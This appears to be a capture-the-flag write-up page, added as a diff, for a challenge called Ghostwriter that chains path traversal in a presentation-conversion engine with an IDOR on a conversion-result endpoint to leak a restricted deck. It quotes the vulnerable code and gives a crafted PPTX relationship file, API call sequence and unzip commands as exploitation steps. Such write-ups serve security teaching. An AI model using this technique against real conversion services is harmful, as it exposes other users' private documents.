@@ -1,0 +1,201 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Local file inclusion (LFI) ----&gt; IDOR</title>
+<link rel="stylesheet" href="../../assets/style.css">
+<link rel="stylesheet" href="../../assets/highlight.css">
+</head>
+<body>
+<div class="sidebar-backdrop" onclick="document.body.classList.remove('menu-open')"></div>
+<div class="app">
+  <nav class="sidebar">
+    <h2>🚩 CTFS</h2>
+    <a class="nav-item" href="../../index.html"><span class="nav-emoji">🏠</span><span>Home</span></a>
+    <a class="nav-item" href="../../ctfs/index.html"><span class="nav-emoji">🚩</span><span>CTFS</span></a>
+    <a class="nav-item" href="../../ctfs/nitectf.html"><span class="nav-emoji">🧪</span><span>niteCTF</span></a>
+    <a class="nav-item active" href="../../ctfs/bsidectf/index.html"><span class="nav-emoji">🚩</span><span>BsideCtf</span></a>
+  </nav>
+  <div class="main">
+    <div class="topbar">
+      <button onclick="document.body.classList.add('menu-open')" aria-label="Open menu">☰</button>
+      <span class="tb-title">Local file inclusion (LFI) ----&gt; IDOR</span>
+    </div>
+    <div class="content">
+<h1 style="font-size:1.3rem;">📄 Local file inclusion (LFI) ----&gt; IDOR</h1>
+<p class="challenge">Ghostwriter — Restricted Document Disclosure via Conversion-Engine SSRF-style File Read</p>
+<a class="home-card download" href="../files/ghostwriter.zip" download><span class="emoji">📎</span>ghostwriter.zip<span class="arrow">⬇</span></a>
+
+<div class="part" style="border-left-color:var(--a)">
+<h2>Summary</h2>
+<p>This challenge contains a Ghostwriter presentation tool that lets members upload ODP/PPTX decks and convert them between formats. The Document-level access control is implemented correctly everywhere a document is read directly (can't read any restricted document in any way). However, two separate, unrelated flaws combine to disclose a restricted document (<code>bureau-closed-session.odp</code>) that normal permission checks should have kept hidden:</p>
+<p><b>1.</b> Media-reference path traversal in the conversion operation: when converting a presentation, the engine blindly follows whatever image/audio path the unzipped pptx declares, instead of making sure that path stays inside its own files. Because of this, an attacker can point that path at any file sitting in the worker's shared storage area — not just the files bundled inside that same pptx — and the engine will read it and hand it back embedded in the converted file. One of the files reachable this way is a shared log that records every user's conversion job IDs.</p>
+<p><b>2.</b> Broken object-level authorization (IDOR) on <code>/api/conversions/&lt;job_id&gt;/result</code> — this endpoint checks only that a job belongs to the caller's workspace, not that the caller is the one who requested it. Any valid job ID in-workspace returns that job's output file.</p>
+<p><b>Chained together:</b> craft a malicious deck → convert it → leak the shared conversion log via bug #1 → read another user's job_id from the log → fetch that job's result via bug #2 → obtain the restricted deck → read the flag embedded as plaintext on its last slide.</p>
+</div>
+
+<div class="part" style="border-left-color:var(--b)">
+<h2>Part 1 — The local file-read primitive</h2>
+
+<div class="step">
+<h3>Where resources get resolved</h3>
+<p><code>worker/resolver.py</code> resolves every image/audio reference declared in a slide:</p>
+<pre class="code"><span class="tok-k">if</span> <span class="tok-v">absolute</span><span class="tok-op">:</span>
+    <span class="tok-v">candidate</span> <span class="tok-op">=</span> <span class="tok-f">_walk</span><span class="tok-op">(</span><span class="tok-v">root</span><span class="tok-op">,</span> <span class="tok-op">[</span><span class="tok-op">]</span><span class="tok-op">,</span> <span class="tok-v">parts</span><span class="tok-op">)</span>          <span class="tok-c"># from WORKER_ROOT</span>
+<span class="tok-k">else</span><span class="tok-op">:</span>
+    <span class="tok-v">candidate</span> <span class="tok-op">=</span> <span class="tok-f">_walk</span><span class="tok-op">(</span><span class="tok-v">root</span><span class="tok-op">,</span> <span class="tok-v">package_start</span><span class="tok-op">,</span> <span class="tok-v">parts</span><span class="tok-op">)</span>  <span class="tok-c"># from the job&#x27;s own package dir</span>
+
+<span class="tok-v">resolved</span> <span class="tok-op">=</span> <span class="tok-v">candidate</span><span class="tok-op">.</span><span class="tok-f">resolve</span><span class="tok-op">(</span><span class="tok-op">)</span>
+<span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span>
+<span class="tok-k">if</span> <span class="tok-k">not</span> <span class="tok-v">resolved</span><span class="tok-op">.</span><span class="tok-f">is_file</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">:</span>
+    <span class="tok-k">raise</span> <span class="tok-f">ResourceError</span><span class="tok-op">(</span><span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">)</span>
+<span class="tok-k">return</span> <span class="tok-v">resolved</span><span class="tok-op">,</span> <span class="tok-v">resolution</span></pre>
+<p><code>root</code> here is <code>config.WORKER_ROOT</code> — a shared directory used by every conversion job on the server, not a per-document sandbox. The code deliberately supports resolving to this root (so decks can reference stock engine assets like <code>engine/media/stock-chime.wav</code>), but nothing stops a reference from pointing anywhere else under that same root.</p>
+</div>
+
+<div class="step">
+<h3>Traversal is bounded, not unlimited</h3>
+<p><code>_walk()</code> pops from an in-memory cursor and never goes negative:</p>
+<pre class="code"><span class="tok-k">def</span> <span class="tok-f">_walk</span><span class="tok-op">(</span><span class="tok-v">root</span><span class="tok-op">,</span> <span class="tok-v">start</span><span class="tok-op">,</span> <span class="tok-v">parts</span><span class="tok-op">)</span><span class="tok-op">:</span>
+    <span class="tok-v">cursor</span> <span class="tok-op">=</span> <span class="tok-f">list</span><span class="tok-op">(</span><span class="tok-v">start</span><span class="tok-op">)</span>
+    <span class="tok-k">for</span> <span class="tok-v">chunk</span> <span class="tok-k">in</span> <span class="tok-v">parts</span><span class="tok-op">:</span>
+        <span class="tok-k">if</span> <span class="tok-v">chunk</span> <span class="tok-op">=</span><span class="tok-op">=</span> <span class="tok-s">&quot;..&quot;</span><span class="tok-op">:</span>
+            <span class="tok-k">if</span> <span class="tok-v">cursor</span><span class="tok-op">:</span>
+                <span class="tok-v">cursor</span><span class="tok-op">.</span><span class="tok-f">pop</span><span class="tok-op">(</span><span class="tok-op">)</span>
+            <span class="tok-k">continue</span>
+        <span class="tok-v">cursor</span><span class="tok-op">.</span><span class="tok-f">append</span><span class="tok-op">(</span><span class="tok-v">chunk</span><span class="tok-op">)</span>
+    <span class="tok-k">return</span> <span class="tok-v">root</span><span class="tok-op">.</span><span class="tok-f">joinpath</span><span class="tok-op">(</span><span class="tok-op">*</span><span class="tok-v">cursor</span><span class="tok-op">)</span></pre>
+<p>So you can't escape <code>WORKER_ROOT</code> entirely (no <code>/etc/passwd</code>, no <code>flag.txt</code> at the app root) — but you can reach anything that physically exists inside it.</p>
+</div>
+
+<div class="step">
+<h3>What actually lives in that root</h3>
+<p><code>worker/namespace.py</code>'s <code>seed()</code> lays out the tree, and critically, writes a shared, cross-user log:</p>
+<pre class="code"><span class="tok-v">log</span> <span class="tok-op">=</span> <span class="tok-v">root</span> <span class="tok-op">/</span> <span class="tok-s">&quot;var&quot;</span> <span class="tok-op">/</span> <span class="tok-s">&quot;log&quot;</span> <span class="tok-op">/</span> <span class="tok-s">&quot;conversion.log&quot;</span>
+<span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span>
+<span class="tok-v">log</span><span class="tok-op">.</span><span class="tok-f">write_text</span><span class="tok-op">(</span><span class="tok-s">f&quot;{stamp} [info] worker {config.WORKER_ID} online, ...\n&quot;</span><span class="tok-op">)</span></pre>
+<p>And every job processed appends a line to it (<code>runner.py</code>):</p>
+<pre class="code"><span class="tok-v">namespace</span><span class="tok-op">.</span><span class="tok-f">log_line</span><span class="tok-op">(</span>
+    <span class="tok-s">f&quot;[info] job={job_id} claimed requester={requester[&#x27;email&#x27;]} &quot;</span>
+    <span class="tok-s">f&quot;source={source_doc[&#x27;filename&#x27;]} {source_format}-&gt;{target_format}&quot;</span>
+<span class="tok-op">)</span></pre>
+<p>This one file records every job_id, every requester, every source document — across all users.</p>
+</div>
+
+<div class="step">
+<h3>Where the read becomes an exfiltration</h3>
+<p>The resolved file's raw bytes are read and embedded into the output conversion, unvalidated:</p>
+<pre class="code"><span class="tok-v">embedded</span><span class="tok-op">.</span><span class="tok-f">append</span><span class="tok-op">(</span>
+    <span class="tok-f">EmbeddedResource</span><span class="tok-op">(</span>
+        <span class="tok-v">slide</span><span class="tok-op">=</span><span class="tok-v">resource</span><span class="tok-op">.</span><span class="tok-v">slide</span><span class="tok-op">,</span>
+        <span class="tok-v">part_name</span><span class="tok-op">=</span><span class="tok-v">part</span><span class="tok-op">,</span>
+        <span class="tok-v">payload</span><span class="tok-op">=</span><span class="tok-v">resource</span><span class="tok-op">.</span><span class="tok-v">path</span><span class="tok-op">.</span><span class="tok-f">read_bytes</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">,</span>   <span class="tok-c"># raw bytes, no content validation</span>
+        <span class="tok-v">rel_type</span><span class="tok-op">=</span><span class="tok-v">REL_IMAGE</span> <span class="tok-k">if</span> <span class="tok-v">resource</span><span class="tok-op">.</span><span class="tok-v">kind</span> <span class="tok-op">=</span><span class="tok-op">=</span> <span class="tok-v">IMAGE</span> <span class="tok-k">else</span> <span class="tok-v">REL_AUDIO</span><span class="tok-op">,</span>
+        <span class="tok-v">source_ref</span><span class="tok-op">=</span><span class="tok-v">resource</span><span class="tok-op">.</span><span class="tok-v">reference</span><span class="tok-op">,</span>
+    <span class="tok-op">)</span>
+<span class="tok-op">)</span></pre>
+<p>There's no check that the bytes are actually an image or audio file — they're just written into a new part in the output zip. Since the attacker owns the input document and therefore owns the resulting conversion job, they can simply download their own output and read that part directly.</p>
+</div>
+
+<div class="step">
+<h3>Why this works at all: how the reference gets in</h3>
+<p class="label">ODP: inline xlink:href in content.xml:</p>
+<pre class="code"><span class="tok-k">&lt;draw:image</span> <span class="tok-v">xlink:href</span>=<span class="tok-s">&quot;/var/log/conversion.log&quot;</span> ...<span class="tok-op">/&gt;</span></pre>
+<p class="label">PPTX: a relationship entry in ppt/slides/_rels/slideN.xml.rels:</p>
+<pre class="code"><span class="tok-k">&lt;Relationship</span> <span class="tok-v">Id</span>=<span class="tok-s">&quot;rId99&quot;</span>
+  <span class="tok-v">Type</span>=<span class="tok-s">&quot;http://schemas.openxmlformats.org/officeDocument/2006/relationships/image&quot;</span>
+  <span class="tok-v">Target</span>=<span class="tok-s">&quot;/var/log/conversion.log&quot;</span><span class="tok-op">/&gt;</span></pre>
+<p>Normally, a relationship entry like <code>rId99</code> is only meaningful if some shape on the slide actually uses it (e.g. a picture element with <code>r:embed="rId99"</code>). You'd expect the parser to check the slide content first and only resolve relationship IDs that are actually referenced. But <code>pptx.py</code>'s parser does the opposite — it reads the slide's <code>.rels</code> file and processes every relationship entry in it, regardless of whether the slide itself ever points to that ID:</p>
+<pre class="code"><span class="tok-v">slide_rels</span> <span class="tok-op">=</span> <span class="tok-f">_rel_map</span><span class="tok-op">(</span><span class="tok-v">slide_path</span><span class="tok-op">.</span><span class="tok-v">parent</span> <span class="tok-op">/</span> <span class="tok-s">&quot;_rels&quot;</span> <span class="tok-op">/</span> <span class="tok-op">(</span><span class="tok-v">slide_path</span><span class="tok-op">.</span><span class="tok-v">name</span> <span class="tok-op">+</span> <span class="tok-s">&quot;.rels&quot;</span><span class="tok-op">)</span><span class="tok-op">)</span>
+<span class="tok-k">for</span> <span class="tok-v">_</span><span class="tok-op">,</span> <span class="tok-op">(</span><span class="tok-v">rtype</span><span class="tok-op">,</span> <span class="tok-v">target</span><span class="tok-op">)</span> <span class="tok-k">in</span> <span class="tok-f">sorted</span><span class="tok-op">(</span><span class="tok-v">slide_rels</span><span class="tok-op">.</span><span class="tok-f">items</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">)</span><span class="tok-op">:</span>
+    <span class="tok-k">if</span> <span class="tok-v">rtype</span> <span class="tok-op">=</span><span class="tok-op">=</span> <span class="tok-v">REL_AUDIO</span><span class="tok-op">:</span>
+        <span class="tok-v">kind</span> <span class="tok-op">=</span> <span class="tok-v">ANIMATION_AUDIO</span>
+    <span class="tok-k">elif</span> <span class="tok-v">rtype</span> <span class="tok-op">=</span><span class="tok-op">=</span> <span class="tok-v">REL_IMAGE</span><span class="tok-op">:</span>
+        <span class="tok-v">kind</span> <span class="tok-op">=</span> <span class="tok-v">IMAGE</span>
+    <span class="tok-k">else</span><span class="tok-op">:</span>
+        <span class="tok-k">continue</span>
+    <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span></pre>
+<p>This means an attacker doesn't need a real picture shape anywhere on the slide — an orphaned relationship entry, unused and invisible in the slide's visible content, is enough on its own to get picked up and resolved.</p>
+</div>
+</div>
+
+<div class="part" style="border-left-color:var(--c)">
+<h2>Part 2 — The IDOR on conversion results</h2>
+<p class="label">api/conversions.py:</p>
+<pre class="code"><span class="tok-f">@bp.get</span><span class="tok-op">(</span><span class="tok-s">&quot;/&lt;job_id&gt;/result&quot;</span><span class="tok-op">)</span>
+<span class="tok-f">@api_login_required</span>
+<span class="tok-k">def</span> <span class="tok-f">job_result</span><span class="tok-op">(</span><span class="tok-v">job_id</span><span class="tok-op">:</span> <span class="tok-v">str</span><span class="tok-op">)</span><span class="tok-op">:</span>
+    <span class="tok-v">conn</span><span class="tok-op">,</span> <span class="tok-v">user</span> <span class="tok-op">=</span> <span class="tok-f">get_db</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">,</span> <span class="tok-f">current_user</span><span class="tok-op">(</span><span class="tok-op">)</span>
+    <span class="tok-v">job</span> <span class="tok-op">=</span> <span class="tok-v">models</span><span class="tok-op">.</span><span class="tok-f">job</span><span class="tok-op">(</span><span class="tok-v">conn</span><span class="tok-op">,</span> <span class="tok-v">job_id</span><span class="tok-op">)</span>
+    <span class="tok-k">if</span> <span class="tok-v">job</span> <span class="tok-k">is</span> <span class="tok-k">None</span> <span class="tok-k">or</span> <span class="tok-v">job</span><span class="tok-op">[</span><span class="tok-s">&quot;workspace_id&quot;</span><span class="tok-op">]</span> <span class="tok-op">!</span><span class="tok-op">=</span> <span class="tok-v">user</span><span class="tok-op">[</span><span class="tok-s">&quot;workspace_id&quot;</span><span class="tok-op">]</span><span class="tok-op">:</span>
+        <span class="tok-k">return</span> <span class="tok-f">api_error</span><span class="tok-op">(</span><span class="tok-s">&quot;job_not_found&quot;</span><span class="tok-op">,</span> <span class="tok-s">f&quot;No conversion job {job_id}.&quot;</span><span class="tok-op">,</span> <span class="tok-n">404</span><span class="tok-op">)</span>
+    <span class="tok-v">rows</span> <span class="tok-op">=</span> <span class="tok-v">models</span><span class="tok-op">.</span><span class="tok-f">artifacts_for_job</span><span class="tok-op">(</span><span class="tok-v">conn</span><span class="tok-op">,</span> <span class="tok-v">job_id</span><span class="tok-op">)</span>
+    <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span>
+    <span class="tok-k">return</span> <span class="tok-f">Response</span><span class="tok-op">(</span><span class="tok-v">payload</span><span class="tok-op">,</span> <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">)</span></pre>
+<p>Compare this to the sibling route just above it in the same file:</p>
+<pre class="code"><span class="tok-f">@bp.get</span><span class="tok-op">(</span><span class="tok-s">&quot;/&lt;job_id&gt;&quot;</span><span class="tok-op">)</span>
+<span class="tok-f">@api_login_required</span>
+<span class="tok-k">def</span> <span class="tok-f">get_job</span><span class="tok-op">(</span><span class="tok-v">job_id</span><span class="tok-op">:</span> <span class="tok-v">str</span><span class="tok-op">)</span><span class="tok-op">:</span>
+    <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span>
+    <span class="tok-k">if</span> <span class="tok-v">job</span> <span class="tok-k">is</span> <span class="tok-k">None</span> <span class="tok-k">or</span> <span class="tok-v">job</span><span class="tok-op">[</span><span class="tok-s">&quot;requester_id&quot;</span><span class="tok-op">]</span> <span class="tok-op">!</span><span class="tok-op">=</span> <span class="tok-v">user</span><span class="tok-op">[</span><span class="tok-s">&quot;id&quot;</span><span class="tok-op">]</span><span class="tok-op">:</span>   <span class="tok-c"># &lt;-- the check that&#x27;s missing in job_result</span>
+        <span class="tok-k">return</span> <span class="tok-f">api_error</span><span class="tok-op">(</span><span class="tok-s">&quot;job_not_found&quot;</span><span class="tok-op">,</span> <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">,</span> <span class="tok-n">404</span><span class="tok-op">)</span></pre>
+<p><code>job_result</code> only checks <code>workspace_id</code>, never <code>requester_id</code>. Any member can fetch the output of any job in their workspace, as long as they know its job_id. The ID itself is high-entropy (<code>job_</code> + 12 chars from a 33-symbol alphabet, <code>ids.py</code>) — not guessable — which is exactly why bug #1 is needed to leak one.</p>
+<p class="note">Note: the equivalent artifact-download route (<code>api/artifacts.py</code>) does this correctly, checking <code>models.can_download_artifact()</code>. Only the conversions blueprint has the gap.</p>
+</div>
+
+<div class="part" style="border-left-color:var(--d)">
+<h2>Exploitation steps</h2>
+
+<div class="step">
+<h3>1. Craft a malicious deck</h3>
+<p>Take any PPTX you own, unzip it, and add (or create) a slide relationship file:</p>
+<p class="label">ppt/slides/_rels/slide1.xml.rels</p>
+<pre class="code">&lt;?xml <span class="tok-v">version</span>=<span class="tok-s">&quot;1.0&quot;</span> <span class="tok-v">encoding</span>=<span class="tok-s">&quot;UTF-8&quot;</span> <span class="tok-v">standalone</span>=<span class="tok-s">&quot;yes&quot;</span>?<span class="tok-op">&gt;</span>
+<span class="tok-k">&lt;Relationships</span> <span class="tok-v">xmlns</span>=<span class="tok-s">&quot;http://schemas.openxmlformats.org/package/2006/relationships&quot;</span><span class="tok-op">&gt;</span>
+  <span class="tok-k">&lt;Relationship</span> <span class="tok-v">Id</span>=<span class="tok-s">&quot;rId99&quot;</span>
+    <span class="tok-v">Type</span>=<span class="tok-s">&quot;http://schemas.openxmlformats.org/officeDocument/2006/relationships/image&quot;</span>
+    <span class="tok-v">Target</span>=<span class="tok-s">&quot;/var/log/conversion.log&quot;</span><span class="tok-op">/&gt;</span>
+<span class="tok-k">&lt;/Relationships</span><span class="tok-op">&gt;</span></pre>
+<p>No real image file is needed anywhere in the package. Rezip it.</p>
+</div>
+
+<div class="step">
+<h3>2. Upload and convert</h3>
+<pre class="code">POST /api/documents          (your malicious pptx)
+POST /api/conversions        (document_id=..., target_format="odp")
+GET  /api/conversions/&lt;job_id&gt;        (poll until status: succeeded)
+GET  /api/conversions/&lt;job_id&gt;/result (download the output)</pre>
+</div>
+
+<div class="step">
+<h3>3. Extract the leaked log</h3>
+<pre class="code">unzip -l result.odp     # find the oddly-named entry, e.g. Media/conversion.log
+unzip -p result.odp Media/conversion.log</pre>
+<p>Output contains lines like:</p>
+<pre class="code">[info] job=job_xxxxxxxxxxxx claimed requester=s.meziane@shellmates.club source=bureau-closed-session.odp odp-&gt;pptx</pre>
+</div>
+
+<div class="step">
+<h3>4. Reuse the leaked job_id (bug #2)</h3>
+<pre class="code">GET /api/conversions/job_xxxxxxxxxxxx/result</pre>
+<p>This streams back the converted bureau-closed-session file directly — no ownership check stops it.</p>
+</div>
+
+<div class="step">
+<h3>5. Read the flag</h3>
+<pre class="code">unzip -p bureau-result.pptx (relevant slide XML)   # or odp content.xml</pre>
+<p>The flag is plaintext on the final "Document control" slide:</p>
+<pre class="code">Copy watermark: &lt;flag&gt;</pre>
+</div>
+</div>
+
+<div class="through">
+<h2>Root cause, one paragraph</h2>
+<p>Authorization was enforced correctly at the document layer (<code>permissions_for()</code>, checked by every document route) but was never re-verified at two derived-resource layers: (a) the conversion engine's resource resolver, which trusts any path a presentation declares as long as it resolves somewhere under a shared root, and (b) the conversion-result endpoint, which checks workspace membership but not per-job ownership. Neither gap is visible from the document permission model alone — both live one layer below it.</p>
+</div>
+    </div>
+  </div>
+</div>
+</body>
+</html>
